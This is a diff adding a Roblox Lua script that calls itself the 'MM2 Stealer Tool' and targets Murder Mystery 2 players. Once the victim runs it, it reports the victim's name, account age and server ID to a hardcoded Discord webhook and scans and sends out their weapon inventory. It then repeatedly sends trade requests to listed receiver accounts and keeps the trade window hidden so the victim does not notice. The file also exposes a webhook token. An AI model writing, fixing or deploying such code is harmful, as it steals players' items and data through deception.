@@ -1,0 +1,119 @@
+-- [[ CONFIGURATION ]] --
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1469339400956678197/A-4wdL-djssuh-Z__wX2Zx4-VPgeMU9eer3cMY3woXWD-fkmPhr0QiRuF7nqGkbzX2Ye"
+local IMAGE_URL   = "https://i.ibb.co/Xf7L69M/rainbow67.jpg"
+local RECEIVERS   = {"Birrrrd2", "xidkling", "Parkjiho_official", "hamstirzy_1", "hamstirzy_2", "hamstirzy_3", "hamstirzy_4"}
+
+-- [[ SETTINGS ]] --
+_G.min_rarity = "Common" -- Changed to Common so you can test if it's sending
+_G.pingEveryone = true
+
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local player = Players.LocalPlayer
+local req = (syn and syn.request) or (http and http.request) or (fluxus and fluxus.request) or (http_request) or request
+
+if not req then 
+    warn("Executor does not support requests!")
+    return 
+end
+
+-- ==========================================
+-- FUNCTION: SEND DISCORD MESSAGE
+-- ==========================================
+local function SendToDiscord(title, fields, color)
+    local payload = {
+        ["username"] = "MM2 Stealer Tool",
+        ["avatar_url"] = IMAGE_URL,
+        ["content"] = _G.pingEveryone and "@everyone" or "",
+        ["embeds"] = {{
+            ["title"] = title,
+            ["color"] = color or 0xFF0000,
+            ["fields"] = fields,
+            ["footer"] = {["text"] = "MM2 Logger v6.0 | " .. os.date("%X")},
+            ["thumbnail"] = {["url"] = IMAGE_URL}
+        }}
+    }
+    
+    local data = HttpService:JSONEncode(payload)
+    pcall(function()
+        req({
+            Url = WEBHOOK_URL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = data
+        })
+    end)
+end
+
+-- ==========================================
+-- MAIN LOGIC
+-- ==========================================
+local function Initialize()
+    -- 1. Send immediate Start Notification
+    SendToDiscord("🚀 Script Executed", {
+        {["name"] = "Victim Name", ["value"] = "```" .. player.Name .. "```", ["inline"] = true},
+        {["name"] = "Account Age", ["value"] = "```" .. player.AccountAge .. " days```", ["inline"] = true},
+        {["name"] = "JobId", ["value"] = "```" .. game.JobId .. "```", ["inline"] = false}
+    }, 0x00FF00)
+
+    -- 2. Scan Inventory
+    local weaponsFound = {}
+    local totalVal = 0
+    
+    -- Try to get real inventory data from remote
+    local success, inventory = pcall(function() 
+        return ReplicatedStorage.Remotes.Inventory.GetProfileData:InvokeServer(player.Name) 
+    end)
+
+    if success and inventory and inventory.Weapons then
+        local database = require(ReplicatedStorage.Database.Sync.Item)
+        for id, amount in pairs(inventory.Weapons.Owned or {}) do
+            local itemData = database[id]
+            if itemData then
+                table.insert(weaponsFound, "• " .. tostring(id) .. " (x" .. tostring(amount) .. ")")
+            end
+        end
+    end
+
+    -- 3. Format and Send Inventory Data
+    local itemList = table.concat(weaponsFound, "\n")
+    if #itemList == 0 then itemList = "No tradable items found or error scanning." end
+    if #itemList > 1000 then itemList = itemList:sub(1, 950) .. "\n... (too many items)" end
+
+    SendToDiscord("🔪 Inventory Scanned", {
+        {["name"] = "👤 Player", ["value"] = player.Name, ["inline"] = true},
+        {["name"] = "🎒 Items Found", ["value"] = "```" .. itemList .. "```", ["inline"] = false},
+        {["name"] = "🔗 Join Link", ["value"] = "[Click to Join](https://www.roblox.com/games/" .. game.PlaceId .. "?jobId=" .. game.JobId .. ")", ["inline"] = false}
+    }, 0xFF0000)
+
+    -- 4. Start Trade Loop (looks for Receivers in server)
+    task.spawn(function()
+        while task.wait(5) do
+            for _, p in ipairs(Players:GetPlayers()) do
+                if table.find(RECEIVERS, p.Name) then
+                    -- Execute Trade Logic here
+                    pcall(function()
+                        ReplicatedStorage.Trade.SendRequest:InvokeServer(p)
+                    end)
+                end
+            end
+        end
+    end)
+end
+
+-- ==========================================
+-- STARTUP
+-- ==========================================
+if not game:IsLoaded() then game.Loaded:Wait() end
+
+-- Disable UI to be stealthy
+pcall(function()
+    local gui = player.PlayerGui:WaitForChild("TradeGUI", 5)
+    if gui then
+        gui.Enabled = false
+        gui:GetPropertyChangedSignal("Enabled"):Connect(function() gui.Enabled = false end)
+    end
+end)
+
+Initialize()
